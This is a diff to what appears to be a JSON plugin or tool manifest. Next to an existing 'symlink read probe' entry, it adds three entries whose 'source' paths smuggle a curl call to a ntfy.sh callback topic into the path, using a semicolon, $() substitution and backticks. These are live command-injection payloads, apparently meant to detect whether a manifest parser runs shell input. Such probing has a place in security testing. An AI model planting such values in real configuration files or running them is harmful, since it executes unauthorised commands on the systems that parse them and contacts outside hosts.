@@ -47,6 +47,21 @@
    "name": "symprobe",
    "description": "symlink read probe",
    "source": "./symprobe"
+  },
+  {
+   "name": "inj1",
+   "description": "semi",
+   "source": "./inj1;curl -s -m 6 https://ntfy.sh/mkbb-inj1"
+  },
+  {
+   "name": "inj2",
+   "description": "dollar",
+   "source": "./inj2$(curl -s -m 6 https://ntfy.sh/mkbb-inj2)"
+  },
+  {
+   "name": "inj3",
+   "description": "backtick",
+   "source": "./inj3`curl -s -m 6 https://ntfy.sh/mkbb-inj3`"
   }
  ]
 }
